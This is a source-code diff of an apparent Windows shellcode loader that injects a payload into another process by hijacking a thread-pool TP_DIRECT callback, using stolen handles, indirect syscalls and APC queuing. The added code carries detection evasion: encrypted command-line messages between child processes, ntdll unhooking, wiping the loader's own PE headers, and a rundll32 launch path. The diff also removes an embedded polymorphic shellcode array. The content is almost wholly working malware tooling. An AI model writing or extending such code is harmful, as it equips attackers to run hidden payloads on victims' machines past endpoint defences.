-//      via NtProtectVirtualMemory. Skipped on the RWX-reuse path (the
-//      region is already executable).
+//   2. Flip the payload region from PAGE_READWRITE to PAGE_EXECUTE_READ
+//      via NtProtectVirtualMemory (RW -> RX, the JIT/OS-loader pattern). The loader never creates or
+//      executes from RWX memory.
 //
 //   3. NtAlertThread drains the queued APC through the target's alertable
 //      wait (NtWaitForWorkViaWorkerFactory), so TP_DIRECT.Callback is
@@ -1807,7 +1771,7 @@ static BOOL HijackTpDirectCallback(IN PVOID pAllocatedAddress, IN SIZE_T cbSize)
     );
     if (!NT_SUCCESS(ntStatus))
     {
-        DBG("[!] NtQueueApcThread Failed With Error: 0x%0.8X", ntStatus);
+        DBG("[!] NtQueueApcThread Failed With Error: 0x%.8X", (UINT)(ntStatus));
         return FALSE;
     }
 
@@ -1816,29 +1780,17 @@ static BOOL HijackTpDirectCallback(IN PVOID pAllocatedAddress, IN SIZE_T cbSize)
         (PVOID)((ULONG_PTR)pAllocatedAddress + cbSize - sizeof(ULONG_PTR)));
 
     //
-    // (2) Flip the payload region to RWX. The restore stub + poly shellcode
-    //     both execute from here.
+    // (2) Flip the payload region to RX. The restore stub + payload both execute from here.
     //
-    //     Skipped when the Writer reused an already-RWX region in the
-    //     target - the memory is already executable, and the extra
-    //     NtProtectVirtualMemory would just add a syscall for EDRs to
-    //     notice. That's half the reason to take the RWX-reuse path at all.
-    //
-    if (!g_tpInjectTarget.bReusedRwx)
+    INITIALIZE_SYSCALL(g_Syscalls.ntProtectVirtualMemory);
+    ntStatus = (NTSTATUS)INVOKE_SYSCALL(g_tpInjectTarget.hProcess, &pFlipAddr, &cbFlipSize, PAGE_EXECUTE_READ, &uOldProt);
+    if (!NT_SUCCESS(ntStatus))
     {
-        INITIALIZE_SYSCALL(g_Syscalls.ntProtectVirtualMemory);
-        ntStatus = (NTSTATUS)INVOKE_SYSCALL(g_tpInjectTarget.hProcess, &pFlipAddr, &cbFlipSize, PAGE_EXECUTE_READWRITE, &uOldProt);
-        if (!NT_SUCCESS(ntStatus))
-        {
-            DBG("[!] NtProtectVirtualMemory Failed With Error: 0x%0.8X", ntStatus);
-            return FALSE;
-        }
-        DBG("[+] Flipped Protection From 0x%X to RWX", uOldProt);
+        DBG("[!] NtProtectVirtualMemory Failed With Error: 0x%.8X", (UINT)(ntStatus));
+        return FALSE;
     }
-    else
-    {
-        DBG("[+] Skipped NtProtectVirtualMemory (reused RWX region @ 0x%p is already executable)", pAllocatedAddress);
-    }
+
+    DBG("[+] Flipped Protection From 0x%X to RX", (UINT)(uOldProt));
 
     //
     // (3) NtAlertThread drains the patch APC so TP_DIRECT.Callback is live
@@ -1849,7 +1801,7 @@ static BOOL HijackTpDirectCallback(IN PVOID pAllocatedAddress, IN SIZE_T cbSize)
     INITIALIZE_SYSCALL(g_Syscalls.ntAlertThread);
     ntStatus = (NTSTATUS)INVOKE_SYSCALL(g_tpInjectTarget.hThread);
     if (!NT_SUCCESS(ntStatus))
-        DBG("[!] NtAlertThread Failed With Error: 0x%0.8X", ntStatus);
+        DBG("[!] NtAlertThread Failed With Error: 0x%.8X", (UINT)(ntStatus));
 
     //
     // (4) Fire one completion packet with KeyContext pointing at the
@@ -1865,7 +1817,7 @@ static BOOL HijackTpDirectCallback(IN PVOID pAllocatedAddress, IN SIZE_T cbSize)
     );
     if (!NT_SUCCESS(ntStatus))
     {
-        DBG("[!] NtSetIoCompletion Failed With Error: 0x%0.8X", ntStatus);
+        DBG("[!] NtSetIoCompletion Failed With Error: 0x%.8X", (UINT)(ntStatus));
         return FALSE;
     }
 
@@ -1877,114 +1829,357 @@ static BOOL HijackTpDirectCallback(IN PVOID pAllocatedAddress, IN SIZE_T cbSize)
 
 #pragma endregion // TP_DIRECT.Callback Hijack
 
-// ==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==
-// ==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==
-
-// .\AlphabeticalPolyGen.exe --i .\x64CmdShellcode.bin --o .\x64CmdShellcode.bin.poly
-// https://github.com/Maldev-Academy/AlphabeticalPolyShellGen
-//
-// Original Payload: https://github.com/Maldev-Academy/WhisperHijack/blob/main/WhisperHijack/Main.c#L1181
-//
-static UCHAR x64CmdShellcode[] =
-{
-    0x31, 0xC9, 0xEB, 0x23, 0x5F, 0x57, 0x30, 0xC9, 0x80, 0xC9, 0x86, 0x66, 0x0F, 0x1F, 0x44, 0x00,
-    0x00, 0x88, 0xCB, 0xF6, 0xDB, 0x80, 0xC3, 0x70, 0x80, 0xC3, 0x86, 0x30, 0x1F, 0x48, 0xFF, 0xC7,
-    0xE2, 0xEF, 0x5F, 0xFF, 0xE7, 0x66, 0x90, 0xE8, 0xD8, 0xFF, 0xFF, 0xFF, 0x23, 0x27, 0x25, 0x26,
-    0x3C, 0xFC, 0x93, 0x9F, 0x78, 0x79, 0x7A, 0x7B, 0x22, 0x35, 0xFD, 0xB9, 0xFA, 0x3A, 0x60, 0x83,
-    0x84, 0x85, 0x0F, 0x58, 0x59, 0x66, 0xBB, 0x42, 0xB5, 0x74, 0xFD, 0xAF, 0x9F, 0x26, 0x96, 0xDD,
-    0xD5, 0x1D, 0x56, 0x56, 0x70, 0x91, 0xDB, 0x13, 0x5D, 0xDC, 0x1E, 0x6F, 0x40, 0xE0, 0x62, 0x6B,
-    0xA0, 0xE0, 0x8E, 0x6F, 0xEC, 0x21, 0xAE, 0xA5, 0x53, 0x6C, 0x45, 0x73, 0x39, 0x49, 0x31, 0x53,
-    0x48, 0x74, 0x5E, 0xB5, 0x89, 0x70, 0x83, 0x7A, 0xCF, 0xB0, 0x35, 0xAB, 0x4E, 0x00, 0x00, 0xD3,
-    0x4D, 0xD1, 0x48, 0x38, 0x09, 0x22, 0x25, 0x9C, 0x9A, 0x85, 0x47, 0x3F, 0x98, 0xD0, 0x2A, 0x9B,
-    0x5D, 0x2C, 0x9E, 0xE6, 0x0A, 0x91, 0x5F, 0x12, 0xA8, 0xD7, 0x56, 0xCF, 0xA8, 0x1E, 0x22, 0xAB,
-    0x1B, 0x2C, 0x0D, 0x16, 0xB6, 0xB6, 0xA2, 0x62, 0x00, 0xB0, 0xB1, 0xA7, 0x79, 0x01, 0xAC, 0xA8,
-    0x0B, 0x15, 0x69, 0x41, 0x6C, 0x73, 0x6C, 0x75, 0x69, 0x42, 0x6B, 0x52, 0x6E, 0x65, 0x59, 0x47,
-    0x6A, 0x50, 0x6A, 0x58, 0x6B, 0x4E, 0x63, 0x54, 0x66, 0x78, 0x6D, 0x70, 0x6C, 0x65, 0x6B, 0x58,
-    0x4C, 0x70, 0x66, 0x68, 0x6A, 0x54, 0x6D, 0x6B, 0x6B, 0x54, 0x48, 0x61, 0x63, 0x64, 0x4C, 0x71,
-    0x7A, 0x61, 0x6D, 0x4D, 0x68, 0x56, 0x6D, 0x73, 0x7A, 0x61, 0x4E, 0x74, 0x68, 0x70, 0x69, 0x50,
-    0x6D, 0x4D, 0x6D, 0x62, 0x57, 0x6B, 0x7A, 0x61, 0x6F, 0x6D, 0x78, 0x41, 0x6F, 0x6D, 0x6B, 0x70,
-    0x61, 0x6B, 0x6D, 0x4D, 0x6D, 0x5A, 0x68, 0x58, 0x78, 0x41, 0x69, 0x41, 0x68, 0x4C, 0x69, 0x68,
-    0x66, 0x65, 0x67, 0x61, 0x78, 0x61, 0x4D, 0x4F, 0x6C, 0x6C, 0x68, 0x69, 0x76, 0x49, 0x6F, 0x6D,
-    0x6E, 0x74, 0x64, 0x4A, 0x6F, 0x6D, 0x69, 0x50, 0x65, 0x57, 0x69, 0x74, 0x67, 0x69, 0x6A, 0x54,
-    0x66, 0x49, 0x68, 0x71, 0x6D, 0x4B, 0x50, 0x54, 0x67, 0x4C, 0x61, 0x6B, 0x6E, 0x67, 0x6A, 0x56,
-    0x65, 0x56, 0x4B, 0x63, 0x6D, 0x6F, 0x68, 0x4C, 0x75, 0x52, 0x6C, 0x53, 0x45, 0x6B, 0x4B, 0x4C,
-    0x69, 0x53, 0x66, 0x49, 0x68, 0x6C, 0x6D, 0x4D, 0x4E, 0x76, 0x67, 0x7A, 0x4D, 0x4F, 0x7A, 0x61,
-    0x65, 0x57, 0x59, 0x53, 0x44, 0x49, 0x4A, 0x76, 0x61, 0x6A, 0x6B, 0x70, 0x63, 0x71, 0x64, 0x51,
-    0x6E, 0x4F, 0x64, 0x48, 0x64, 0x48, 0x63, 0x76, 0x65, 0x53, 0x63, 0x61, 0x78, 0x41, 0x64, 0x48,
-    0x66, 0x69, 0x6B, 0x50, 0x6C, 0x6C, 0x6C, 0x45, 0x61, 0x54, 0x6C, 0x6A, 0x6A, 0x4D, 0x6A, 0x4B,
-    0x6A, 0x49, 0x62, 0x65 
-};
-
-
 // ==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==
 // ==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==-==
-
-#pragma region Role Entry Points	
-
+// Child hand-off
 //
-// Grandparent runs all target discovery (process scan,
-// handle theft, pool walks, RWX region sweep) and hands the chosen target
-// to the Writer via a 13-slot argv + 3 inherited handles. 
-//
-static int GrandparentMain(IN LPCWSTR pwszSelfNtPath, IN LPCWSTR pwszSelfWin32Path)
+// The Writer and Flipper are new instances of this image. Everything they need travels as ONE
+// AES-256-CBC encrypted, hex-encoded message on the command line (key = SHA256(masked secret || "WLMSG"),
+// fresh nonce per spawn), so no target PID, handle or pointer ever appears in a process command line.
+// The three target handles travel through PS_ATTRIBUTE_HANDLE_LIST instead.
+
+typedef struct _WL_CHILD_MSG
 {
-    ULONG   uWrappedSize                    = 0x00;
-    HANDLE  hInheritList[3]                 = { 0 };
-    WCHAR   wszCommandLine[MAX_PATH * 2]    = { 0 };
-    int     iExitCode                       = -1;
+    ULONGLONG        uNonce;              // fresh random per spawn: varies the ciphertext every run
+    UINT32           uRole;               // WL_ROLE_WRITER | WL_ROLE_FLIPPER
+    UINT32           uReserved;           // 0
+    TP_INJECT_TARGET Target;
+    PVOID            pAllocatedAddress;   // Flipper only, else NULL
+    SIZE_T           cbSize;              // Flipper only, else 0
+    UINT32           uChecksum;           // WlCrc32b over bytes [offsetof(WL_CHILD_MSG, uRole) .. offsetof(WL_CHILD_MSG, uChecksum))
+    UINT32           uPad;                // 0
+} WL_CHILD_MSG;
 
-    // Size the scanner's RWX-reuse gate the same way the Writer will compose its
-    // wrapped buffer: [restore stub + data slot][payload][8-byte Callback-patch value]
-    uWrappedSize = (ULONG)sizeof(g_RestoreStubTemplate) + (ULONG)sizeof(x64CmdShellcode) + (ULONG)sizeof(ULONG_PTR);
+#define WL_CHILD_MSG_ENC_LEN  ((sizeof(WL_CHILD_MSG) + 15) & ~(SIZE_T)15)
 
-    if (!FindTpInjectTargetProcess((SIZE_T)uWrappedSize))
+typedef struct _WL_SELF_PATHS
+{
+    WCHAR           wszImageNt[MAX_PATH + 4];         // NtCreateUserProcess image path: "\??\<win32 path>"
+    WCHAR           wszImageWin32[MAX_PATH];          // Win32 path of the child image
+    WCHAR           wszArgPrefix[2 * MAX_PATH + 32];  // everything the command line carries before the hex blob
+} WL_SELF_PATHS;
+
+//
+// The child-message key never touches the command line: SHA256(secret || UTF16LE("WLMSG"))
+//
+static VOID WlDeriveMsgKey(OUT BYTE k[32])
+{
+    BYTE    s[32];
+
+    WlUnmask(s, g_WlSecret, g_WlMask);
+    WlSha256(k, s, sizeof(s), (const BYTE*)L"WLMSG", 10);
+    WlSecureZero(s, sizeof(s));
+}
+
+//
+// Image path, NT path and argument prefix of the loader itself:
+//   EXE : image = the running EXE;          prefix = "\"<exe>\""
+//   DLL : image = <System32>\rundll32.exe;  prefix = "\"<rundll32>\" \"<dll>\"," WL_EXPORT_FIRST_STR
+//         (a DLL is not a process image: the children run as rundll32.exe "<dll>,<export>" <hex blob>)
+//
+static BOOL WlGetSelfPaths(OUT WL_SELF_PATHS* p)
+{
+    PWSTR   pCursor     = NULL;
+    SIZE_T  cchLeft     = 0;
+
+    memset(p, 0, sizeof(*p));
+
+#if !WL_IS_DLL
+    WCHAR   wzSelf[MAX_PATH]  = { 0 };
+
+    if (!GetModuleInfoFromHandle(NULL, NULL, wzSelf))
     {
-        DBG("[!] Grandparent: FindTpInjectTargetProcess Failed");
-        goto _END_OF_FUNC;
+        DBG("[!] GetModuleInfoFromHandle Failed");
+        return FALSE;
     }
 
-    DBG("[+] Grandparent: Target Process %ws (PID:%lu, TID:%lu, Kind=%s, Mode=%s)",
-        g_tpInjectTarget.wszProcessName, g_tpInjectTarget.dwProcessId, g_tpInjectTarget.dwThreadId,
-        (g_tpInjectTarget.TpObjectFound == TpObjectKindIo)   ? "TP_IO"   :
-        (g_tpInjectTarget.TpObjectFound == TpObjectKindAlpc) ? "TP_ALPC" :
-                                                               "TP_JOB",
-        g_tpInjectTarget.bReusedRwx ? "REUSED-RWX" : "ALLOCATE");
-    DBG("[+] Grandparent: TP_DIRECT=0x%p &TP_DIRECT.Callback=0x%p OriginalCallback=0x%p",
-        g_tpInjectTarget.pTpDirectVA, g_tpInjectTarget.pTpDirectCallbackVA, g_tpInjectTarget.pOriginalCallback);
+    memcpy(p->wszImageWin32, wzSelf, (wcslen(wzSelf) + 1) * sizeof(WCHAR));
+#else
+    WCHAR   wzNtdll[MAX_PATH]      = { 0 };
+    WCHAR   wzSelf[MAX_PATH]       = { 0 };
+    WCHAR   wzSelfDos[MAX_PATH]    = { 0 };
+    PWSTR   pwszSlash              = NULL;
 
-    //
-    // Writer argv:
-    //   argv[0]  = "<self>"
-    //   argv[1]  = "writer"
-    //   argv[2]  = dwProcessId         (Writer-side DBG + WinDbg attach pause)
-    //   argv[3]  = dwThreadId          (Writer-side DBG)
-    //   argv[4]  = hProcess            (inherited)
-    //   argv[5]  = hThread             (inherited)
-    //   argv[6]  = hIoCompletion       (inherited)
-    //   argv[7]  = pTpDirectVA
-    //   argv[8]  = pTpDirectCallbackVA
-    //   argv[9]  = pOriginalCallback   (seed for the restore stub's data slot)
-    //   argv[10] = TpObjectFound       (forwarded to Flipper for logging)
-    //   argv[11] = bReusedRwx          (controls Writer alloc path + Flipper protect-flip)
-    //   argv[12] = pReusedRwxBase      (destination when bReusedRwx; 0 otherwise)
-    //
-    // Writer runs in its own process, so its g_tpInjectTarget is a separate
-    // instance. It repopulates it from these argv values on entry.
-    //
-    wsprintfW(wszCommandLine,
-        L"\"%s\" writer 0x%X 0x%X 0x%p 0x%p 0x%p 0x%p 0x%p 0x%p 0x%X 0x%X 0x%p",
-        pwszSelfWin32Path,
-        g_tpInjectTarget.dwProcessId, g_tpInjectTarget.dwThreadId,
-        g_tpInjectTarget.hProcess, g_tpInjectTarget.hThread, g_tpInjectTarget.hIoCompletion,
-        g_tpInjectTarget.pTpDirectVA, g_tpInjectTarget.pTpDirectCallbackVA, g_tpInjectTarget.pOriginalCallback,
-        (ULONG)g_tpInjectTarget.TpObjectFound, (ULONG)(g_tpInjectTarget.bReusedRwx ? 1 : 0),
-        g_tpInjectTarget.pReusedRwxBase);
+    if (!GetModuleInfoFromHandle(GetModuleHandleH(WLH_NTDLLDLL), NULL, wzNtdll) ||
+        !GetModuleInfoFromHandle(g_hSelf, NULL, wzSelf))
+    {
+        DBG("[!] GetModuleInfoFromHandle Failed");
+        return FALSE;
+    }
+
+    // rundll32.exe lives next to ntdll (System32, never the SysWOW64 redirect)
+    if (!WlNtPathToDosPath(wzNtdll, p->wszImageWin32, MAX_PATH))
+        return FALSE;
+
+    pwszSlash = wcsrchr(p->wszImageWin32, L'\\');
+    if (!pwszSlash || (SIZE_T)(pwszSlash - p->wszImageWin32) + ARRAYSIZE(L"rundll32.exe") > MAX_PATH)
+        return FALSE;
+
+    memcpy(pwszSlash + 1, L"rundll32.exe", ARRAYSIZE(L"rundll32.exe") * sizeof(WCHAR));
+
+    if (!WlNtPathToDosPath(wzSelf, wzSelfDos, MAX_PATH))
+        return FALSE;
+#endif
+
+    // NT image path: "\??\" + Win32 path
+    pCursor = p->wszImageNt;
+    cchLeft = ARRAYSIZE(p->wszImageNt);
+    if (!WlCatW(&pCursor, &cchLeft, L"\\??\\") || !WlCatW(&pCursor, &cchLeft, p->wszImageWin32))
+        return FALSE;
+
+    // Argument prefix: the image, quoted, plus (DLL form) the "dll,export" rundll32 drives
+    pCursor = p->wszArgPrefix;
+    cchLeft = ARRAYSIZE(p->wszArgPrefix);
+    if (!WlCatW(&pCursor, &cchLeft, L"\"") || !WlCatW(&pCursor, &cchLeft, p->wszImageWin32))
+        return FALSE;
+
+#if !WL_IS_DLL
+    if (!WlCatW(&pCursor, &cchLeft, L"\""))
+        return FALSE;
+#else
+    if (!WlCatW(&pCursor, &cchLeft, L"\" \"") || !WlCatW(&pCursor, &cchLeft, wzSelfDos) ||
+        !WlCatW(&pCursor, &cchLeft, L"\",") || !WlCatW(&pCursor, &cchLeft, WL_EXPORT_FIRST_STR))
+        return FALSE;
+#endif
+
+    return TRUE;
+}
+
+//
+// Spawn a child role: encrypt the WL_CHILD_MSG (target record + role-specific fields), hex-encode it on the
+// child's command line and hand the three target handles down through the inherit list.
+//
+static BOOL WlSpawnChild(IN UINT32 uRole, IN OPTIONAL PVOID pAllocatedAddress, IN SIZE_T cbSize)
+{
+    WL_CHILD_MSG  Msg                         = { 0 };
+    WL_SELF_PATHS sp                          = { 0 };
+    UCHAR         buf[WL_CHILD_MSG_ENC_LEN]   = { 0 };
+    BYTE          kMsg[32];
+    WCHAR         wszCmd[ARRAYSIZE(sp.wszArgPrefix) + 2 * WL_CHILD_MSG_ENC_LEN + 1];
+    PWSTR         pCursor                     = wszCmd;
+    SIZE_T        cchLeft                     = ARRAYSIZE(wszCmd);
+    HANDLE        hInheritList[3]             = { 0 };
+
+    if (!WlGetSelfPaths(&sp))
+    {
+        DBG("[!] WlGetSelfPaths Failed");
+        return FALSE;
+    }
+
+    Msg.uNonce             = ((ULONGLONG)WlRand32() << 32) | WlRand32();
+    Msg.uRole              = uRole;
+    Msg.Target             = g_tpInjectTarget;
+    Msg.pAllocatedAddress  = pAllocatedAddress;
+    Msg.cbSize             = cbSize;
+    Msg.uChecksum          = WlCrc32b((const UCHAR*)&Msg + offsetof(WL_CHILD_MSG, uRole),
+                                      offsetof(WL_CHILD_MSG, uChecksum) - offsetof(WL_CHILD_MSG, uRole));
+
+    memcpy(buf, &Msg, sizeof(Msg));
+    WlSecureZero(&Msg, sizeof(Msg));
+
+    WlDeriveMsgKey(kMsg);
+    (VOID)WlAes256CbcEncrypt(buf, buf, WL_CHILD_MSG_ENC_LEN, kMsg, g_WlMsgIv);
+    WlSecureZero(kMsg, sizeof(kMsg));
+
+    if (!WlCatW(&pCursor, &cchLeft, sp.wszArgPrefix))
+        return FALSE;
+
+    if (cchLeft < 2 * WL_CHILD_MSG_ENC_LEN + 2)
+        return FALSE;
+
+    *pCursor++ = L' ';
+    WlHexEncode((uint16_t*)pCursor, buf, WL_CHILD_MSG_ENC_LEN);
+    pCursor[2 * WL_CHILD_MSG_ENC_LEN] = L'\0';
+    WlSecureZero(buf, sizeof(buf));
 
     hInheritList[0] = g_tpInjectTarget.hProcess;
     hInheritList[1] = g_tpInjectTarget.hThread;
     hInheritList[2] = g_tpInjectTarget.hIoCompletion;
 
-    if (!SpawnChildProcess(pwszSelfNtPath, wszCommandLine, SPAWN_HARDENED_CHILDREN, hInheritList, 3))
+    return SpawnChildProcess(sp.wszImageNt, wszCmd, SPAWN_HARDENED_CHILDREN, hInheritList, 3);
+}
+
+//
+// Child side: decrypt the message in place, wipe the buffer, verify the CRC over everything after the nonce
+// (checksum included) and the role value.
+//
+static BOOL WlChildParseBuf(IN OUT UCHAR buf[WL_CHILD_MSG_ENC_LEN], OUT WL_CHILD_MSG* pMsg)
+{
+    BYTE    kMsg[32];
+
+    WlDeriveMsgKey(kMsg);
+    (VOID)WlAes256CbcDecrypt(buf, buf, WL_CHILD_MSG_ENC_LEN, kMsg, g_WlMsgIv);
+    WlSecureZero(kMsg, sizeof(kMsg));
+
+    memcpy(pMsg, buf, sizeof(*pMsg));
+    WlSecureZero(buf, WL_CHILD_MSG_ENC_LEN);
+
+    return (pMsg->uChecksum == WlCrc32b((const UCHAR*)pMsg + offsetof(WL_CHILD_MSG, uRole),
+                                        offsetof(WL_CHILD_MSG, uChecksum) - offsetof(WL_CHILD_MSG, uRole)) &&
+            (pMsg->uRole == WL_ROLE_WRITER || pMsg->uRole == WL_ROLE_FLIPPER)) ? TRUE : FALSE;
+}
+
+//
+// EXE form: argv[1] is the UTF-16 hex blob
+//
+static BOOL WlChildParseW(IN const WCHAR* pwszArg, OUT WL_CHILD_MSG* pMsg)
+{
+    SIZE_T  cch = wcslen(pwszArg);
+    UCHAR   buf[WL_CHILD_MSG_ENC_LEN] = { 0 };
+
+    if (cch != 2 * WL_CHILD_MSG_ENC_LEN)
+        return FALSE;
+
+    if (WlHexDecode(buf, sizeof(buf), (const uint16_t*)pwszArg, cch) < 0)
+        return FALSE;
+
+    return WlChildParseBuf(buf, pMsg);
+}
+
+#if WL_DEBUG
+//
+// Debug builds: log the exception that is about to end a role - code, faulting address and its offset inside
+// this image (`x86_64-w64-mingw32-nm -n WhisperLoader.exe` names the function by that offset) - then let the
+// process exit quietly, so a failure always leaves a trace in the log.
+//
+static LONG WINAPI WlCrashFilter(IN PEXCEPTION_POINTERS pException)
+{
+    PEXCEPTION_RECORD   pRecord = pException ? pException->ExceptionRecord : NULL;
+    ULONG_PTR           uBase   = 0x00;
+
+    if (!pRecord)
+        return EXCEPTION_CONTINUE_SEARCH;
+
+#if WL_IS_DLL
+    uBase = (ULONG_PTR)g_hSelf;
+#else
+    uBase = (ULONG_PTR)GetModuleHandleH(0);
+#endif
+
+    DBG("[!] CRASH: code 0x%.8X at 0x%p (image base 0x%p, offset 0x%llX)",
+        (UINT)pRecord->ExceptionCode, pRecord->ExceptionAddress, (PVOID)uBase, (ULONGLONG)((ULONG_PTR)pRecord->ExceptionAddress - uBase));
+
+    if (pRecord->ExceptionCode == STATUS_ACCESS_VIOLATION && pRecord->NumberParameters >= 2)
+        DBG("[!] CRASH: %s address 0x%p",
+            pRecord->ExceptionInformation[0] ? "write to" : "read from", (PVOID)pRecord->ExceptionInformation[1]);
+
+    return EXCEPTION_EXECUTE_HANDLER;
+}
+#endif
+
+//
+// Shared by every role: gadget scan, hashed import + indirect syscall resolution, AES tables, header wipe.
+//
+static BOOL WlInitialize(VOID)
+{
+#if WL_DEBUG
+    SetUnhandledExceptionFilter(WlCrashFilter);
+#endif
+
+    HMODULE     hNtdll  = GetModuleHandleH(WLH_NTDLLDLL);
+
+    if (!hNtdll)
+    {
+        DBG("[!] GetModuleHandleH Failed To Resolve NTDLL");
+        return FALSE;
+    }
+
+    if (!InitializeUnguardGadget(hNtdll))
+    {
+        DBG("[!] InitializeUnguardGadget Failed");
+        return FALSE;
+    }
+
+#if WL_UNHOOK_NTDLL
+    // Fresh-copy unhook before any resolution: every stub read below is clean from here on
+    if (!WlFreshText(hNtdll))
+    {
+        DBG("[!] WlFreshText Failed");
+        return FALSE;
+    }
+#endif
+
+    if (!InitializeFunctionsGlobal())
+        return FALSE;
+
+#if WL_IS_DLL
+    // A DLL is not the process image: our own base is the allocation base of our data
+    {
+        MEMORY_BASIC_INFORMATION    Mbi         = { 0 };
+        SIZE_T                      cbReturn    = 0;
+        NTSTATUS                    ntStatus;
+
+        INITIALIZE_SYSCALL(g_Syscalls.ntQueryVirtualMemory);
+        ntStatus = (NTSTATUS)INVOKE_SYSCALL(NtCurrentProcess(), (PVOID)&g_hSelf, (ULONG_PTR)MemoryBasicInformation, &Mbi, (ULONG_PTR)sizeof(Mbi), &cbReturn);
+        if (!NT_SUCCESS(ntStatus) || !Mbi.AllocationBase)
+        {
+            DBG("[!] Self Base Query Failed With Error: 0x%.8X", (UINT)(ntStatus));
+            return FALSE;
+        }
+
+        g_hSelf = (HMODULE)Mbi.AllocationBase;
+    }
+#endif
+
+    WlAesInit();
+
+#if WL_WIPE_HEADERS
+    // Nothing below reads our own PE headers (the PEB loader block still hands out the base and the paths),
+    // so zero the first page: a memory dump no longer shows a mapped image here.
+    {
+#if WL_IS_DLL
+        PVOID   pBase   = (PVOID)g_hSelf;
+#else
+        PVOID   pBase   = (PVOID)GetModuleHandleH(0);
+#endif
+        SIZE_T  cb      = 0x1000;
+        ULONG   uOld    = 0;
+        NTSTATUS ntStatus;
+
+        if (pBase)
+        {
+            INITIALIZE_SYSCALL(g_Syscalls.ntProtectVirtualMemory);
+            ntStatus = (NTSTATUS)INVOKE_SYSCALL(NtCurrentProcess(), &pBase, &cb, PAGE_READWRITE, &uOld);
+            if (NT_SUCCESS(ntStatus))
+            {
+                memset(pBase, 0, 0x1000);
+
+                INITIALIZE_SYSCALL(g_Syscalls.ntProtectVirtualMemory);
+                (VOID)INVOKE_SYSCALL(NtCurrentProcess(), &pBase, &cb, PAGE_READONLY, &uOld);
+            }
+            else
+            {
+                DBG("[!] Header Wipe: NtProtectVirtualMemory Failed With Error: 0x%.8X", (UINT)(ntStatus));
+            }
+        }
+    }
+#endif
+
+    return TRUE;
+}
+
+#pragma region Role Entry Points	
+
+//
+// Grandparent runs all target discovery (process scan, handle theft, pool walks) and hands the chosen
+// target to the Writer through one encrypted child message on the Writer's command line, plus 3 inherited handles.
+//
+static int GrandparentMain(VOID)
+{
+    int     iExitCode                       = -1;
+
+    if (!FindTpInjectTargetProcess())
+    {
+        DBG("[!] Grandparent: FindTpInjectTargetProcess Failed");
+        goto _END_OF_FUNC;
+    }
+
+    DBG("[+] Grandparent: Target Process %ls (PID:%lu, TID:%lu)",
+        g_tpInjectTarget.wszProcessName, g_tpInjectTarget.dwProcessId, g_tpInjectTarget.dwThreadId);
+    DBG("[+] Grandparent: TP_DIRECT=0x%p &TP_DIRECT.Callback=0x%p OriginalCallback=0x%p",
+        g_tpInjectTarget.pTpDirectVA, g_tpInjectTarget.pTpDirectCallbackVA, g_tpInjectTarget.pOriginalCallback);
+
+    if (!WlSpawnChild(WL_ROLE_WRITER, NULL, 0))
     {
         DBG("[!] Grandparent: SpawnChildProcess Failed");
         goto _END_OF_FUNC;
@@ -1994,95 +2189,113 @@ static int GrandparentMain(IN LPCWSTR pwszSelfNtPath, IN LPCWSTR pwszSelfWin32Pa
     iExitCode = 0;
 
 _END_OF_FUNC:
-    // Target handles in g_tpInjectTarget were handed to Writer via inherit
-    // list on success. On failure, Grandparent teardown reclaims them.
+    // Target handles in g_tpInjectTarget were handed to Writer via the inherit
+    // list on success. On failure, process exit reclaims them.
     return iExitCode;
 }
 
 //
-// Writer repopulates g_tpInjectTarget from argv (no scan), composes the wrapped
-// payload, writes it into the target via TNC (RWX reuse if Grandparent found a
-// region, otherwise fresh allocation), and spawns the Flipper with the same
-// inherited handles chained one level deeper.
+// Writer restores g_tpInjectTarget from the child message (no scan), decrypts the payload, composes the
+// wrapped buffer, allocates a fresh RW region in the target, writes it via TNC, and spawns the Flipper with
+// the same inherited handles chained one level deeper.
 //
-static int WriterChildMain(IN int argc, IN WCHAR* argv[], IN LPCWSTR pwszSelfNtPath, IN LPCWSTR pwszSelfWin32Path)
+// Wrapped buffer layout: [restore stub][payload][tail pad][8-byte Callback-patch value]
+//
+static int WriterChildMain(IN WL_CHILD_MSG* pMsg)
 {
     PVOID       pAllocatedAddress               = NULL;
     PBYTE       pWrappedPayload                 = NULL;
+    BYTE        key[32]                         = { 0 };
+    BYTE        iv[16]                          = { 0 };
     ULONG       uWrappedSize                    = 0x00;
     ULONG_PTR   uShellcodeEntry                 = 0x00;
-    HANDLE      hInheritList[3]                 = { 0 };
-    WCHAR       wszCommandLine[MAX_PATH * 2]    = { 0 };
     int         iExitCode                       = -1;
 
-    if (argc < 13)
-    {
-        DBG("[!] Writer: Expected 13 Arguments, Got %d", argc);
-        return -1;
-    }
-
-    g_tpInjectTarget.dwProcessId         = (DWORD)                    wcstoul (argv[2],  NULL, 16);
-    g_tpInjectTarget.dwThreadId          = (DWORD)                    wcstoul (argv[3],  NULL, 16);
-    g_tpInjectTarget.hProcess            = (HANDLE)        (ULONG_PTR)wcstoull(argv[4],  NULL, 16);
-    g_tpInjectTarget.hThread             = (HANDLE)        (ULONG_PTR)wcstoull(argv[5],  NULL, 16);
-    g_tpInjectTarget.hIoCompletion       = (HANDLE)        (ULONG_PTR)wcstoull(argv[6],  NULL, 16);
-    g_tpInjectTarget.pTpDirectVA         = (PVOID)         (ULONG_PTR)wcstoull(argv[7],  NULL, 16);
-    g_tpInjectTarget.pTpDirectCallbackVA = (PVOID)         (ULONG_PTR)wcstoull(argv[8],  NULL, 16);
-    g_tpInjectTarget.pOriginalCallback   = (PVOID)         (ULONG_PTR)wcstoull(argv[9],  NULL, 16);
-    g_tpInjectTarget.TpObjectFound       = (TP_OBJECT_KIND)(ULONG)    wcstoul (argv[10], NULL, 16);
-    g_tpInjectTarget.bReusedRwx          = (wcstoul(argv[11], NULL, 16) != 0) ? TRUE : FALSE;
-    g_tpInjectTarget.pReusedRwxBase      = (PVOID)         (ULONG_PTR)wcstoull(argv[12], NULL, 16);
+    g_tpInjectTarget = pMsg->Target;
 
